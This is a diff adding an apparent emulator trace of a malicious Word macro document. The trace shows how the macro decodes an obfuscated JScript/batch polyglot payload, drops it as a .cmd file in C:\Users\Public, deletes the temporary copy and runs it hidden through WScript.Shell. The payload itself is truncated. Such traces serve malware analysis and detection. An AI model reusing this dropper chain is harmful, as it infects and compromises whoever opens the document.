@@ -1,0 +1,24 @@
+== Unified Trace ==
+DOC:document                                     , Load              , opened Word 97-2003 document (.doc); container: CFB compound file
+DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoint: Lopt_OnDisconnected
+VBA:ThisDocument.cls:72::Lopt72                  , StringValue       , Lopt72 -> "Ws[c]ript /e:JScript \"%~f0\""
+VBA:ThisDocument.cls:95::Kiter                   , StringValue       , Ji_ujo -> "/*\t\u{6}Ws[c]ript /e:JScript \"%~f0\"\t\u{6}*/\t\u{6} Trrrrr=1; do {  /* V  FORMTEXT   \u{2002}\u{2002}\u{2002}\u{2002}\u{2002} ersion 0.0056   FORMTEXT   \u{2002}\u{2002}\u{2002}\u{2002}\u{2002} ASCII Code HTML Symbol:  HTML Color Names HTTP status codes:  */; Trrrrr++; } while (Trrrrr<2);try{ lEoVYminded26ko=\'ya Users must be assigned the Shut down the system user right to shut down a local  [... value shortened ...] 'undefined\';lEoVYsharp91ko=\'undefined\';lEoVYtemperat14ko=\'undefined\';\n  CONTROL MsTscAx.MsTscAx.9 \\s    \n\n\n\n"
+VBA:ThisDocument.cls:97::Kiter                   , EnvEmulation      , Environ("USERPROFILE") -> "C:\\Users\\Public"
+VBA:ThisDocument.cls:102::Kiter                  , EnvEmulation      , FreeFile -> 1
+VBA:ThisDocument.cls:106::Kiter                  , FullEvaluation    , Open "C:\\Users\\Public\\Document-247" As 1
+VBA:ThisDocument.cls:108::Kiter                  , HostAction        , Put 1 "/*\t\u{6}Ws[c]ript /e:JScript \"%~f0\"\t\u{6}*/\t\u{6} Trrrrr=1; do {  /* V  FORMTEXT   \u{2002}\u{2002}\u{2002}\u{2002}\u{2002} ersion 0.0056   FORMTEXT   \u{2002}\u{2002}\u{2002}\u{2002}\u{2002} ASCII Code HTML Symbol:  HTML Color Names HTTP status codes:  */; Trrrrr++; } while (Trrrrr<2);try{ lEoVYminded26ko=\'ya Users must be assigned the Shut down the system user right to shut down a local or r [... value shortened ...] 'undefined\';lEoVYsharp91ko=\'undefined\';lEoVYtemperat14ko=\'undefined\';\n  CONTROL MsTscAx.MsTscAx.9 \\s    \n\n\n\n"
+VBA:ThisDocument.cls:110::Kiter                  , FullEvaluation    , Close 1 
+VBA:ThisDocument.cls:42::Lopt7                   , StringValue       , Lopt7 -> ".cm[d]"
+VBA:ThisDocument.cls:43::Lopt7                   , StringValue       , Lopt7 -> ".cm[d]"
+VBA:ThisDocument.cls:112::Kiter                  , HostAction        , FileCopy "C:\\Users\\Public\\Document-247", "C:\\Users\\Public\\Document-2471.cm[d]"
+VBA:ThisDocument.cls:114::Kiter                  , HostAction        , Kill "C:\\Users\\Public\\Document-247"
+VBA:ThisDocument.cls:42::Lopt7                   , StringValue       , Lopt7 -> ".cm[d]"
+VBA:ThisDocument.cls:43::Lopt7                   , StringValue       , Lopt7 -> ".cm[d]"
+VBA:ThisDocument.cls:116::Kiter                  , StringValue       , Kilerd -> "C:\\Users\\Public\\Document-2471.cm[d]"
+VBA:ThisDocument.cls:81::Loki_Scroll             , FullEvaluation    , With Object(ActiveDocument.Content.Find)
+VBA:ThisDocument.cls:84::Loki_Scroll             , HostAction        , Object(ActiveDocument.Content.Find).Execute("Datadoato1", Empty, 2, true)
+VBA:ThisDocument.cls:43::Lopt7                   , StringValue       , Lopt7 -> "WScript.Shell"
+VBA:ThisDocument.cls:86::Loki_Scroll             , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ThisDocument.cls:86::Loki_Scroll             , HostAction        , CallByName(Object(WScript.Shell), "Run", "\u{1e}\u{1e}", 0)
+VBA:ThisDocument.cls:125::Lopt_OnDisconnected    , FullEvaluation    , Object(Me).Close()
+VBA:ThisDocument.cls:17::mctlControl_Enter       , EnvEmulation      , MsgBox(mctlControl.Name & " On Enter Event") -> 1
